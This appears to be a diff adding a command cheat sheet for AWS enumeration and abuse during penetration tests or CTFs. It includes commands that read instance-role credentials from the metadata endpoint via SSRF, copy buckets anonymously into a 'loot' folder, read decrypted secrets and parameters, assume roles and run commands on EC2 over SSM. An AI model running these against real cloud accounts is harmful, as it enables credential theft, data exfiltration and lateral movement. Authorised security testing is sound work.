@@ -1,0 +1,80 @@
+% cloud, aws
+@ vars-common
+
+; AWS enumeration/abuse. The `aws` CLI IS installed. Heavier audit tooling is not
+; (install hints inline): pacu (pip install pacu), ScoutSuite (pip install scoutsuite),
+; enumerate-iam (github.com/andresriancho/enumerate-iam).
+
+$ profile: aws configure list-profiles 2>/dev/null
+$ region: echo 'us-east-1 us-west-2 eu-west-1' | tr ' ' '\n'
+
+; ---- Who am I / credential setup ----
+
+# whoami (account id, user/role ARN) — first thing after getting keys
+aws sts get-caller-identity
+
+# use a named profile / set keys inline for one command
+AWS_ACCESS_KEY_ID=<id> AWS_SECRET_ACCESS_KEY=<secret> aws sts get-caller-identity
+
+# configure a profile interactively
+aws configure --profile <profile>
+
+; ---- Grab creds from a compromised instance (SSRF / shell) ----
+
+# IMDSv1 (SSRF): list then read the instance role creds
+curl -s http://169.254.169.254/latest/meta-data/iam/security-credentials/
+curl -s http://169.254.169.254/latest/meta-data/iam/security-credentials/<role>
+
+# IMDSv2 (token required): get token, then query
+TOKEN=$(curl -s -X PUT "http://169.254.169.254/latest/api/token" -H "X-aws-ec2-metadata-token-ttl-seconds: 60"); curl -s -H "X-aws-ec2-metadata-token: $TOKEN" http://169.254.169.254/latest/meta-data/iam/security-credentials/
+
+; ---- S3 ----
+
+# list a bucket anonymously (common CTF misconfig)
+aws s3 ls s3://<bucket> --no-sign-request
+
+# recursively copy a bucket down
+aws s3 cp s3://<bucket> ./loot --recursive --no-sign-request
+
+# list all buckets you can see with creds
+aws s3api list-buckets
+
+; ---- IAM (enumerate your rights / the account) ----
+
+# dump the entire IAM config in one call (very noisy but gold)
+aws iam get-account-authorization-details
+
+# what policies are attached to me
+aws iam list-attached-user-policies --user-name <user>
+
+# can I do X? (dry-run authorization)
+aws iam simulate-principal-policy --policy-source-arn <arn> --action-names 's3:GetObject'
+
+; ---- Secrets / parameters (frequent cred stash) ----
+
+# list + read Secrets Manager secrets
+aws secretsmanager list-secrets
+aws secretsmanager get-secret-value --secret-id <name>
+
+# SSM Parameter Store (grab SecureString values decrypted)
+aws ssm get-parameters-by-path --path / --recursive --with-decryption
+
+; ---- Privilege escalation / lateral ----
+
+# assume a role you're allowed to (returns temp creds)
+aws sts assume-role --role-arn <arn> --role-session-name s
+
+# run a command on an EC2 instance via SSM (if ssm:SendCommand)
+aws ssm send-command --document-name AWS-RunShellScript --targets Key=instanceids,Values=<id> --parameters 'commands=["id"]'
+
+; ---- Service enumeration ----
+
+# EC2 instances (with IPs), Lambda, RDS
+aws ec2 describe-instances --query 'Reservations[].Instances[].[InstanceId,PrivateIpAddress,PublicIpAddress]' --output table
+aws lambda list-functions
+aws rds describe-db-instances
+
+; ---- Automated audit (not installed) ----
+; enumerate-iam.py --access-key <id> --secret-key <secret>   (brute your own perms)
+; pacu            : import keys, run modules (iam__enum_permissions, s3__* , etc.)
+; scout suite     : scout aws  -> HTML report of misconfigs
